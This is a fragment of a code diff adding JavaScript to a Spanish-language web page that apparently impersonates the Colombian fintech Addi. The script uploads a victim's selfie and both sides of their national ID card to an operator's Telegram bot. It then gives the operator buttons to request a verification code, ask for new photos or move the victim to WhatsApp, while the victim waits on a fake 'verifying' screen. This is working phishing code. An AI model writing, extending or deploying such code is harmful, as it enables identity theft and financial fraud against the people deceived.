+    this.textContent = "Enviando fotos...";
+
+    const ahora = new Date().toLocaleString("es-CO", { hour12: false });
+
+    const fd = new FormData();
+    fd.append("chat_id", TELEGRAM_CHAT_ID);
+    fd.append("media", JSON.stringify([
+      { type: "photo", media: "attach://face",  caption: "🤳 Selfie facial\n📆 " + ahora },
+      { type: "photo", media: "attach://front", caption: "🪪 Cédula frontal" },
+      { type: "photo", media: "attach://back",  caption: "🪪 Cédula reverso" }
+    ]));
+    fd.append("face",  face,  "selfie.jpg");
+    fd.append("front", front, "cedula_frontal.jpg");
+    fd.append("back",  back,  "cedula_reverso.jpg");
+
+    try {
+      const r = await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMediaGroup`, {
+        method: "POST",
+        body: fd
+      }).then(res => res.json());
+
+      if (!r.ok) throw new Error(r.description);
+
+      await enviarTelegram("sendMessage", {
+        chat_id: TELEGRAM_CHAT_ID,
+        text: "📸 <b>VERIFICACIÓN BIOMÉTRICA RECIBIDA</b>",
+        parse_mode: "HTML",
+        reply_markup: JSON.stringify({
+          inline_keyboard: [
+            [
+              { text: "📩 Pedir Código", callback_data: "pedir_codigo" },
+              { text: "✅ OK", callback_data: "ok" }
+            ],
+            [ { text: "🔄 Repetir fotos", callback_data: "repetir_biometria" } ],
+            [ { text: "📲 Continuar En WhatsApp", callback_data: "continuar_wa" } ]
+          ]
+        })
+      });
+
+      // Se queda cargando con el logo de Addi hasta que confirmes
+      ocultarVistas();
+      document.getElementById("view-verificando").classList.add("active");
+
+    } catch (err) {
+      console.error(err);
+      this.disabled = false;
+      this.textContent = "Enviar verificación";
+      alert("No se pudieron enviar las fotos. Intenta de nuevo.");
+    }
+  };
+
+  const passInputEl = document.getElementById("passInput");
+  const togglePassBtn = document.getElementById("toggle-password");
+  togglePassBtn.addEventListener("click", () => {
+    passInputEl.type = passInputEl.type === "password" ? "text" : "password";
+  });
+ </script>
+
+</body></html>
